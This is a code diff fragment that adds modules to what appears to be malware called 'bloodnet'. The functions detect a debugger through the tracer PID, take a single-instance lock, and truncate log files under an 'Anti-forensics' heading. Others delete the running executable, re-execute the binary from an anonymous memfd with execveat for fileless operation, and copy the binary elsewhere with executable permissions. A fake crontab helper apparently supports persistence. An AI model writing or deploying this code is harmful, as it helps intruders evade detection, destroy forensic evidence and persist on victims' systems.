+    let n: u64 = try { std.num.parse_u64(field)? } catch {
+        std.Malformed { .. } => 0u64,
+        std.Overflow { .. } => 0u64,
+    }
+    n.to_u32()
+}
+
+pub fn is_traced() -> bool needs { std.os.Libc } {
+    tracer_pid() != 0u32
+}
+
+// ---------------------------------------------------------------------------
+// Single-instance lock (flock)
+// ---------------------------------------------------------------------------
+
+pub struct LockHandle {
+    pub fd: i32,
+    pub path: str,
+    pub pid: u32,
+}
+
+pub enum LockOutcome {
+    Acquired { handle: LockHandle },
+    Busy { holder: str },
+    Error { code: i32 },
+}
+
+/// Opens `path` (creating parents), takes a non-blocking exclusive `flock`, writes our pid
+/// into the file and returns the open descriptor in the handle. A held lock reports `.Busy`
+/// with the pid text the holder wrote. Releases on [[lock_release]] or process exit.
+pub fn lock_acquire(path: str) -> LockOutcome needs { std.os.Libc, StealthSys } {
+    if !ensure_parent(path) { return .Error { code: std.os.ENOENT } }
+    let fd: std.os.Fd = try { std.os.open(path, std.os.O_RDWR | std.os.O_CREAT, MODE_LOCK)? } catch {
+        std.os.Errno { code } => return .Error { code },
+    }
+    let lock_err: i32 = try { std.os.flock(fd, std.os.FlockMode.ExclusiveNonBlocking)?; 0 } catch {
+        std.os.Errno { code } => code,
+    }
+    if lock_err != 0 {
+        std.os.close_quiet(move fd)
+        if lock_err == E_LOCK_BUSY || lock_err == E_LOCK_BUSY_BSD {
+            let holder = read_text_opt(path) ?? ""
+            return .Busy { holder: strip_trailing_newline(holder) }
+        }
+        return .Error { code: lock_err }
+    }
+    let raw: i32 = std.os.into_raw(fd)
+    let pid: u32 = std.os.current_pid()
+    let ptext = "${pid}\n"
+    let pb: [u8] = ptext
+    let werr: i32 = try { std.os.write_raw_all(raw, pb)?; 0 } catch { std.os.Errno { code } => code }
+    if werr == 0 {
+        let trunc_rc: i32 = try { StealthSys.ftruncate(raw, ptext.len.to_i64())?; 0 } catch { std.os.Errno { .. } => 0 }
+        let _ = trunc_rc
+    }
+    .Acquired { handle: LockHandle { fd: raw, path: path.clone(), pid } }
+}
+
+pub fn lock_release(handle: LockHandle) needs { std.os.Libc } {
+    std.os.close_quiet(std.os.from_raw(handle.fd))
+}
+
+// ---------------------------------------------------------------------------
+// Anti-forensics: log truncation, self-delete, tracer check
+// ---------------------------------------------------------------------------
+
+pub struct WipeOutcome {
+    pub path: str,
+    pub ok: bool,
+    pub before: u64,
+    pub after: u64,
+    pub detail: str,
+}
+
+fn truncate_one_inner(path: str) -> (u64, u64) needs { std.os.Libc } fails { std.os.Errno } {
+    let fd: std.os.Fd = std.os.open(path, std.os.O_WRONLY, 0u32)?
+    defer std.os.close_quiet(move fd)
+    let st0: std.sys.CStat = fd.fstat()?
+    let b0: i64 = std.sys.stat_size(st0)
+    let before: u64 = if b0 > 0i64 { b0.to_u64() } else { 0u64 }
+    std.os.ftruncate(mut fd, 0u64)?
+    let st1: std.sys.CStat = fd.fstat()?
+    let b1: i64 = std.sys.stat_size(st1)
+    let after: u64 = if b1 > 0i64 { b1.to_u64() } else { 0u64 }
+    (before, after)
+}
+
+/// Truncates each path to zero bytes via `open(O_WRONLY)` + `ftruncate(fd, 0)`, reporting the
+/// size observed by `fstat` before and after.
+pub fn truncate_logs(paths: [str]) -> Vec<WipeOutcome> needs { std.os.Libc } {
+    let out: Vec<WipeOutcome> = Vec.new()
+    for p in paths {
+        let w: WipeOutcome = try {
+            let (before, after) = truncate_one_inner(p)?
+            WipeOutcome { path: p.clone(), ok: after == 0u64, before, after, detail: "truncated".clone() }
+        } catch {
+            std.os.Errno { code } => WipeOutcome { path: p.clone(), ok: false, before: 0u64, after: 0u64, detail: "errno=${code}" },
+        }
+        out.push(w)
+    }
+    out
+}
+
+pub struct SelfDeleteOutcome {
+    pub path: str,
+    pub ok: bool,
+    pub already: bool,
+    pub errno: i32,
+    pub exists_after: bool,
+}
+
+/// Unlinks the running executable (via `/proc/self/exe`). The mapped image stays alive.
+pub fn self_delete() -> SelfDeleteOutcome needs { std.os.Libc } {
+    let path: str = try { std.os.self_path()? } catch {
+        std.os.Errno { code } => return SelfDeleteOutcome { path: "".clone(), ok: false, already: false, errno: code, exists_after: true },
+    }
+    if path.ends_with(" (deleted)") {
+        return SelfDeleteOutcome { path, ok: true, already: true, errno: 0, exists_after: false }
+    }
+    let (removed, code) = unlink_quiet(path.clone())
+    let _ = removed
+    let gone: bool = !exists_quiet(path.clone())
+    SelfDeleteOutcome { path, ok: code == 0 && gone, already: false, errno: code, exists_after: !gone }
+}
+
+// ---------------------------------------------------------------------------
+// memfd_create + execveat(AT_EMPTY_PATH) self re-exec from memory
+// ---------------------------------------------------------------------------
+
+pub struct MemexecOutcome {
+    pub ok: bool,
+    pub errno: i32,
+    pub memfd: i32,
+    pub bytes: u64,
+    pub argv_n: u64,
+    pub env_n: u64,
+    pub detail: str,
+}
+
+/// Path from `/proc/self/exe` (for a memfd image this is `/memfd:name (deleted)`).
+pub fn self_exe_path() -> str needs { std.os.Libc } {
+    try { std.os.self_path()? } catch { std.os.Errno { .. } => "" }
+}
+
+pub fn is_memfd_exec() -> bool needs { std.os.Libc } {
+    self_exe_path().starts_with("/memfd:")
+}
+
+pub fn memfd_stage_env() -> bool needs { std.sys.Env } {
+    (std.sys.Env.var("BLOODNET_MEMFD_STAGE") ?? "") == "1"
+}
+
+fn copy_exe_to_fd(out_fd: i32) -> (bool, u64, i32) needs { std.os.Libc } {
+    let src: std.os.Fd = try { std.os.open("/proc/self/exe", std.os.O_RDONLY, 0u32)? } catch {
+        std.os.Errno { code } => return (false, 0u64, code),
+    }
+    let buf: Vec<u8> = Vec.filled(65536u64, 0u8)
+    let total: u64 = 0u64
+    let failed: i32 = 0i32
+    let eof: bool = false
+    while !eof {
+        let chunk = buf.slice_mut(0u64, 65536u64)
+        let got: u64 = try { src.read(mut chunk)? } catch {
+            std.os.Errno { code } => { failed = code; 0u64 },
+        }
+        if failed != 0i32 { break }
+        if got == 0u64 {
+            eof = true
+            break
+        }
+        let werr: i32 = try { std.os.write_raw_all(out_fd, chunk[0..got])?; 0 } catch {
+            std.os.Errno { code } => code,
+        }
+        if werr != 0i32 {
+            failed = werr
+            break
+        }
+        total = total + got
+    }
+    std.os.close_quiet(move src)
+    (failed == 0i32, total, failed)
+}
+
+fn build_cstr_array(items: Vec<std.ffi.CStr>) -> u64 needs { StealthSys, std.Unsafe } {
+    if items.len() == 0u64 { return 0u64 }
+    let raw: u64 = StealthSys.malloc((items.len() + 1u64) * 8u64)
+    if raw == 0u64 { return 0u64 }
+    let p = std.ffi.MutPtr.from_raw<u64>(raw)
+    for i in 0..items.len() {
+        let c = items[i]
+        p.write_at(i, c.as_ptr())
+    }
+    p.write_at(items.len(), 0u64)
+    raw
+}
+
+fn memexec_in_arena() -> MemexecOutcome needs { std.os.Libc, StealthSys, std.Unsafe, std.sys.Env, std.mem.Arena } {
+    let fd: i32 = try { StealthSys.memfd_create(c"bloodnet", 0u32)? } catch {
+        std.os.Errno { code } => return MemexecOutcome { ok: false, errno: code, memfd: -1, bytes: 0u64, argv_n: 0u64, env_n: 0u64, detail: "memfd_create failed errno=${code}" },
+    }
+    let (copied_ok, copied, copy_err) = copy_exe_to_fd(fd)
+    if !copied_ok {
+        std.os.close_quiet(std.os.from_raw(fd))
+        return MemexecOutcome { ok: false, errno: copy_err, memfd: -1, bytes: copied, argv_n: 0u64, env_n: 0u64, detail: "copy /proc/self/exe failed errno=${copy_err}" }
+    }
+    let argv: Vec<std.ffi.CStr> = Vec.new()
+    if std.os.argv0_bytes() is .Some(b0) {
+        let c0: std.ffi.CStr = try { std.ffi.CStr.from_bytes(b0.view_of())? } catch { std.Malformed { .. } => c"bloodnet" }
+        argv.push(c0)
+    } else {
+        argv.push(c"bloodnet")
+    }
+    for a in std.os.args() {
+        let ca: std.ffi.CStr = try { std.ffi.CStr.from_str(a)? } catch { std.Malformed { .. } => c"?" }
+        argv.push(ca)
+    }
+    let envp_vec: Vec<std.ffi.CStr> = Vec.new()
+    for e in std.os.environ_bytes() {
+        let es = std.text.from_utf8_lossy(e.view_of())
+        if es.starts_with("BLOODNET_MEMFD_STAGE=") { continue }
+        let ce_opt: Option<std.ffi.CStr> = try { .Some(std.ffi.CStr.from_bytes(e.view_of())?) } catch { std.Malformed { .. } => .None }
+        if ce_opt is .Some(ce) { envp_vec.push(ce) }
+    }
+    envp_vec.push(c"BLOODNET_MEMFD_STAGE=1")
+    let argv_n: u64 = argv.len()
+    let env_n: u64 = envp_vec.len()
+    let argv_ptr: u64 = build_cstr_array(argv)
+    let envp_ptr: u64 = build_cstr_array(envp_vec)
+    if argv_ptr == 0u64 || envp_ptr == 0u64 {
+        if argv_ptr != 0u64 { StealthSys.free(argv_ptr) }
+        if envp_ptr != 0u64 { StealthSys.free(envp_ptr) }
+        std.os.close_quiet(std.os.from_raw(fd))
+        return MemexecOutcome { ok: false, errno: 12, memfd: -1, bytes: copied, argv_n, env_n, detail: "malloc failed for argv/envp" }
+    }
+    let exec_err: i32 = try {
+        let _ = StealthSys.execveat(fd, c"", argv_ptr, envp_ptr, AT_EMPTY_PATH)?
+        0
+    } catch {
+        std.os.Errno { code } => code,
+    }
+    // Reached only when execveat fails.
+    StealthSys.free(argv_ptr)
+    StealthSys.free(envp_ptr)
+    std.os.close_quiet(std.os.from_raw(fd))
+    MemexecOutcome {
+        ok: false,
+        errno: exec_err,
+        memfd: -1,
+        bytes: copied,
+        argv_n,
+        env_n,
+        detail: if exec_err == 0 { "execveat returned without exec".clone() } else { "execveat failed errno=${exec_err}" },
+    }
+}
+
+/// Copies `/proc/self/exe` into an anonymous memfd, builds `argv`/`envp` (adding
+/// `BLOODNET_MEMFD_STAGE=1`) and calls `execveat(fd, "", argv, envp, AT_EMPTY_PATH)`.
+/// On success this never returns; on failure it returns the errno and detail.
+pub fn memfd_reexec() -> MemexecOutcome needs { std.os.Libc, StealthSys, std.Unsafe, std.sys.Env } {
+    provide { std.mem.Arena } { memexec_in_arena() }
+}
+
+/// Writes a shell script (used by tests/demo for a fake `crontab`) with mode 0755.
+pub fn make_script(path: str, text: str) -> bool needs { std.os.Libc } {
+    write_exec_file(path, text)
+}
+
+/// Copies the running executable (`/proc/self/exe`) to `path` with `mode` (e.g. 493 for 0755).
+pub fn copy_self_to(path: str, mode: u32) -> (bool, u64, i32) needs { std.os.Libc } {
+    if !ensure_parent(path) { return (false, 0u64, 2) }
+    let flags: i32 = std.os.O_WRONLY | std.os.O_CREAT | std.os.O_TRUNC
+    let out: std.os.Fd = try { std.os.open(path, flags, mode)? } catch { std.os.Errno { code } => return (false, 0u64, code) }
+    let (ok, total, err) = copy_exe_to_fd(out.borrow().raw_fd())
+    if ok {
+        let fchmod_rc: i32 = try { std.os.fchmod(out.borrow().raw_fd(), mode)?; 0 } catch { std.os.Errno { .. } => 0 }
+        let _ = fchmod_rc
+    }
+    std.os.close_quiet(move out)
+    (ok, total, err)
+}
